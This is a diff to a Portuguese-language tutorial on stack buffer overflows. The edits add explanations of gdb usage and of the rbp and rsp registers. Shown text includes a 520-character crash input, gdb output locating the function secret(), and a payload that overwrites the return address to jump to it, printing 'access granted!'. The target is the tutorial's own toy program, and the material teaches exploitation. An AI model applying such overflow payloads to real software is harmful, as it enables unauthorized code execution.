@@ -6,7 +6,7 @@ memória associado a uma determinada variável.
 Este tipo de prática pode ser utilizado para substituir o valor
 de registradores que determinam o fluxo de execução do programa.
 Nesse caso, ao explorar uma falha como essa, seria possível
-introduzir código objeto no espaço associado ao buffer e colocar
+introduzir código objeto no espaço associado ao *buffer* e colocar
 o endereço desse código no registrador de instrução.
 Dessa forma, seria possível executar código arbitrário em um
 computador com a permissão do usuário associado ao programa que
@@ -128,7 +128,7 @@ segmentação.
 
 ```console
 $ ./example $(python -c "print('A' * 520)")
-(...)
+[...]
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 Segmentation fault
 ```
@@ -138,6 +138,11 @@ programa objeto e tentar idenficar como executar a função `secret()`.
 
 ## Revelação
 
+O [GNU Project Debugger](https://www.sourceware.org/gdb/) pode ser
+utilizado no terminal com o comando `gdb`.
+A seguir ele é utilizado para carregar o código objeto `example`
+com a opção `--quiet` para suprimir mensagens indesejadas.
+
 ```gdb
 $ gdb --quiet example
 Reading symbols from example...
@@ -145,20 +150,18 @@ Reading symbols from example...
 (gdb) 
 ```
 
-É possível utilizar o comando `run` para executar o programa carregado pelo *debugger*.
-
-```gdb
-(gdb) run my-content-by-argument
-Starting program: /home/security/example my-content-by-argument
-my-content-by-argument
-[Inferior 1 (process 7765) exited normally]
-(gdb) 
-```
+É possível utilizar o comando `run` para executar o programa carregado pelo
+*debugger*.
+Os argumentos para execução do programa podem ser passados logo após o
+comando.
+Utilizando o tamanho do argumento encontrado anteriormente,
+`$(python -c "print('A' * 520)")`, é possível replicar a falha de
+segmentação dentro do ambiente de depuração.
 
 ```gdb
 (gdb) run $(python -c "print('A' * 520)")
 Starting program: /home/security/example $(python3 -c "print('A' * 520)")
-(...)
+[...]
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 
 Program received signal SIGSEGV, Segmentation fault.
@@ -170,6 +173,22 @@ Program received signal SIGSEGV, Segmentation fault.
 ```
 
 ```gdb
+(gdb) info registers
+[...]
+rbp            0x4141414141414141  0x4141414141414141
+rsp            0x7fffffffdf60      0x7fffffffdf60
+[...]
+(gdb) 
+```
+O registrador `rbp`, denominado *base pointer*, aponta para a base do
+*stack frame* atual.
+Já o registrador `rsp`, denominado *stack pointer*, aponta para o topo do
+*stack frame* atual.
+O que pode-se verificar é que ao explorar o *buffer overflow* passando
+uma *string* de 520 caracters `'A'`, o registrador `rbp` foi sobrescrito
+com o valor `0x4141414141414141` (equivalente em ASCII a `AAAAAAAA`).
+
+```gdb
 (gdb) info address secret
 Symbol "secret" is at 0x555555555145 in a file compiled without debugging.
 (gdb)
@@ -178,7 +197,7 @@ Symbol "secret" is at 0x555555555145 in a file compiled without debugging.
 ```gdb
 (gdb) run $(python3 -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
 Starting program: /home/security/example $(python3 -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
-(...)
+[...]
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEQUUUU
 access granted!
 
